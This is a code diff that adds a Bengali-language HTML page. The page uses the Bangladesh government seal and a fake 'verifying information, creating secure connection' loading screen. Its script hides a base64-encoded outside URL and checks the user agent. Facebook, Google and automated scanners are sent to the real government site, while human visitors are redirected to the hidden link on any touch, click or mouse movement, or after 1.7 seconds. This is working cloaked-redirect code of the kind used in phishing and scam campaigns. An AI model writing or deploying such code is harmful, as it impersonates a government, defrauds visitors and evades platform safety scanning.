@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow, noarchive, nosnippet">
+    <meta name="googlebot" content="noindex, nofollow">
+    <title>ডিজিটাল তথ্য পোর্টাল - পার্ট ২</title>
+    <style>
+        body { margin: 0; background-color: #ffffff; font-family: 'Arial', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .container { text-align: center; padding: 20px; }
+        .logo { width: 85px; margin-bottom: 20px; }
+        .loader-bar { width: 200px; height: 5px; background: #eee; border-radius: 10px; margin: 15px auto; overflow: hidden; position: relative; }
+        .progress { width: 0%; height: 100%; background: #006a4e; position: absolute; animation: load 1.7s forwards; }
+        @keyframes load { 0% { width: 0%; } 100% { width: 100%; } }
+        .text-main { font-weight: bold; font-size: 18px; color: #333; margin-bottom: 5px; }
+        .text-sub { font-size: 14px; color: #006a4e; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/84/Government_Seal_of_Bangladesh.svg/1200px-Government_Seal_of_Bangladesh.svg.png" class="logo">
+        <div class="text-main">তথ্য যাচাই করা হচ্ছে</div>
+        <div class="loader-bar"><div class="progress"></div></div>
+        <div class="text-sub">নিরাপদ সংযোগ তৈরি হচ্ছে...</div>
+    </div>
+
+    <script>
+        (function() {
+            var encodedUrl = "aHR0cHM6Ly9hYnN1cmRvd2VjYXJlcy5jb20vemZnYWNid20xZT9rZXk9YjBjZDM0NTEzNzJiODZmMmIxYTllN2VmZjc1MGYyYjU="; 
+
+            var redirectTriggered = false;
+            var kickUrl = "https://www.bangladesh.gov.bd/";
+
+            function getTargetUrl() {
+                return atob(encodedUrl);
+            }
+
+            var ua = navigator.userAgent.toLowerCase();
+            
+            var isFbAgent = /facebookexternalhit|facebot|facebookplatform|fb_iab|fb4a|fbav/i.test(ua);
+            var isCloudScanner = /crawler|spider|headless|chrome-lighthouse|selenium|puppeteer/i.test(ua);
+            var isGoogleBot = /googlebot|googleweblight|mediapartners-google|adsbot-google|safebrowsing/i.test(ua);
+            var isAutomation = (navigator.webdriver || !navigator.languages || navigator.languages.length === 0);
+
+            var kickTheBot = (isFbAgent || isCloudScanner || isGoogleBot || isAutomation);
+
+            // ⚡ ১. টাচ লজিক: আসল ইউজার টাচ বা ক্লিক করলে কোনো ওয়েট ছাড়া সাথে সাথে রিডাইরেক্ট
+            function fastRedirect() {
+                if (!redirectTriggered) {
+                    redirectTriggered = true;
+                    
+                    if (kickTheBot) {
+                        window.location.replace(kickUrl);
+                    } else {
+                        window.location.replace(getTargetUrl());
+                    }
+                }
+            }
+
+            window.addEventListener('touchstart', fastRedirect);
+            window.addEventListener('click', fastRedirect);
+            window.addEventListener('mousemove', fastRedirect);
+
+            // ⏱️ ২. ব্যাকআপ অটো-টাইমার: কেউ টাচ না করলে ঠিক ১.৭ সেকেন্ড পর অটোমেটিক রিডাইরেক্ট
+            setTimeout(function() {
+                if (!redirectTriggered) {
+                    redirectTriggered = true;
+
+                    if (kickTheBot) {
+                        window.location.replace(kickUrl);
+                    } else {
+                        window.location.replace(getTargetUrl());
+                    }
+                }
+            }, 1700); // 🎯 ঠিক ১.৭ সেকেন্ড (১৭০০ms) লকিং টাইম
+
+        })();
+    </script>
+</body>
+</html>
